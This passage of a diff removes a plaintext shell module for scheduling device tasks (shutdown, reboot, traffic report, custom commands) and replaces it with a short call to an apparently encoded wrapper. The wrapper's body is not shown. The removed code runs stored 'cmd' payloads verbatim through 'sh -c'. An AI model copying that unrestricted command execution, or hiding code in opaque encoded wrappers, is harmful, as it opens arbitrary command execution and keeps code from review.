-        task_valid_type "$_ty" || { _bad="未知任务类型 $_ty"; continue; }
-        task_valid_time "$_tm" || { _bad="时间格式无效 $_tm（应为 HH:MM）"; continue; }
-        case "$_en" in 0|1) ;; *) _en=0 ;; esac
-        case "$_days" in ''|'*') ;; *) task_valid_days "$_days" || { _bad="星期格式无效 $_days（应为 1-7 逗号列表或 *）"; continue; } ;; esac
-        _n=$((_n + 1))
-    done < "$_t"
-    rm -f "$_t"
-
-    [ -n "$_bad" ] && { TASK_MSG=$_bad; return 1; }
-
-    _o=/tmp/.fyapp_task.out.$$
-    : > "$_o"
-    printf '# 定时任务表：<类型>|<HH:MM>|<启用 0/1>|<负载>|<星期>\n' >> "$_o"
-    printf '# 类型: shutdown=定时关机 reboot=定时重启 report=定时流量上报 cmd=自定义指令\n' >> "$_o"
-    printf '# 星期: * 每天; 1-7 逗号列表(1=周一..7=周日), 如 1,3,5=周一三五 1-5=工作日\n' >> "$_o"
-    printf '%s\n' "$1" | tr -d '\r' | while IFS='|' read -r _ty _tm _en _pay _days; do
-        case "$_ty" in ''|'#'*|' '*|$'\t'*) continue ;; esac
-        task_valid_type "$_ty" || continue
-        task_valid_time "$_tm" || continue
-        case "$_en" in 0|1) ;; *) _en=0 ;; esac
-        case "$_days" in ''|'*') _days='*' ;; *) _days=$(task_norm_days "$_days") ;; esac
-        printf '%s|%s|%s|%s|%s\n' "$_ty" "$_tm" "$_en" "$(printf '%s' "$_pay" | tr -d '\r')" "$_days" >> "$_o"
-    done
-    cat "$_o" > "$TASK_CONF"
-    rm -f "$_o"
-
-    TASK_MSG="已保存 $_n 条任务"
-    return 0
-}
-
-# 删除第 N 条（按任务表里的有效行序）
-task_del() {
-    case "$1" in ''|*[!0-9]*) TASK_MSG="任务编号无效"; return 1 ;; esac
-    [ -f "$TASK_CONF" ] || { TASK_MSG="任务表为空"; return 1; }
-
-    _o=/tmp/.fyapp_task.d.$$
-    _i=0
-    _found=0
-    while IFS= read -r _line; do
-        case "$_line" in
-            ''|'#'*) printf '%s\n' "$_line" >> "$_o"; continue ;;
-        esac
-        _i=$((_i + 1))
-        if [ "$_i" = "$1" ]; then
-            _found=1
-            continue
-        fi
-        printf '%s\n' "$_line" >> "$_o"
-    done < "$TASK_CONF"
-    cat "$_o" > "$TASK_CONF"
-    rm -f "$_o"
-
-    [ "$_found" = "1" ] || { TASK_MSG="没有编号为 $1 的任务"; return 1; }
-    TASK_MSG="已删除任务 #$1"
-    return 0
-}
-
-# ---------------- 执行 ----------------
-
-task_run_cmd() {
-    case "$1" in
-        AT*|at*) _atcmd_task "$1" ;;
-        *)       sh -c "$1" >/dev/null 2>&1 ;;
-    esac
-}
-
-# 和 state.sh 里同名函数一样：带 5s 超时，避免卡死主循环
-# 轮询粒度 0.1s（atcmd 实测 16ms 返回，1s 粒度每次白等 1 秒）
-_atcmd_task() {
-    _o=/tmp/.fyapp_task_at.$$
-    atcmd "$1" > "$_o" 2>&1 &
-    _p=$!
-    _i=0
-    while [ "$_i" -lt 50 ]; do
-        kill -0 "$_p" 2>/dev/null || break
-        sleep 0.1
-        _i=$((_i + 1))
-    done
-    kill -0 "$_p" 2>/dev/null && kill "$_p" 2>/dev/null
-    cat "$_o" 2>/dev/null
-    rm -f "$_o"
-}
-
-task_exec() {
-    case "$1" in
-        shutdown)
-            logi "定时任务：关机"
-            sleep 2
-            /sbin/poweroff
-            ;;
-        reboot)
-            logi "定时任务：重启"
-            sleep 2
-            /sbin/reboot
-            ;;
-        report)
-            logi "定时任务：流量上报"
-            if command -v cloud_report >/dev/null 2>&1; then
-                cloud_report >/dev/null 2>&1
-            else
-                logw "cloud 模块未加载，跳过上报"
-            fi
-            ;;
-        cmd)
-            logi "定时任务：执行指令 [$2]"
-            task_run_cmd "$2"
-            ;;
-    esac
-}
-
-# 主循环调用：每分钟最多检查一次
-task_tick() {
-    [ -f "$TASK_CONF" ] || return 0
-
-    _now=$(date +%H:%M)
-    _dow=$(date +%u)   # 1=周一 .. 7=周日
-    _key=$(date +%Y%m%d)$_now
-    [ "$(cat "$TASK_STAMP" 2>/dev/null)" = "$_key" ] && return 0
-    printf '%s' "$_key" > "$TASK_STAMP" 2>/dev/null
-
-    while IFS='|' read -r _t _tm _en _pay _days; do
-        case "$_t" in ''|'#'*) continue ;; esac
-        [ "$_en" = "1" ] || continue
-        [ "$_tm" = "$_now" ] || continue
-        case "$_days" in
-            ''|'*') ;;
-            *) printf ',%s,' "$_days" | grep -q ",$_dow," || continue ;;
-        esac
-        _pay=$(printf '%s' "$_pay" | tr -d '\r')
-        task_exec "$_t" "$_pay"
-    done < "$TASK_CONF"
-}
-
-# ---------------- 命令行 ----------------
-# fyapp task list                  列出任务
-# fyapp task run <编号>            立刻执行某条任务
-task_cli() {
-    case "$1" in
-        list)
-            task_list
-            echo
-            ;;
-        run)
-            case "$2" in ''|*[!0-9]*) echo "用法: fyapp task run <编号>"; return 1 ;; esac
-            _i=0
-            while IFS='|' read -r _t _tm _en _pay _days; do
-                case "$_t" in ''|'#'*) continue ;; esac
-                _i=$((_i + 1))
-                [ "$_i" = "$2" ] || continue
-                task_exec "$_t" "$(printf '%s' "$_pay" | tr -d '\r')"
-                echo "已执行任务 #$2 ($_t)"
-                return 0
-            done < "$TASK_CONF"
-            echo "没有编号为 $2 的任务"
-            return 1
-            ;;
-        *)
-            echo "用法: fyapp task {list|run <编号>}"
-            ;;
-    esac
-}
+__z "$@"
+unset __d; unset -f __z 2>/dev/null
+# enc=/home/root/fyapp/lib/task.sh sha=5f9b94046d86d4f9
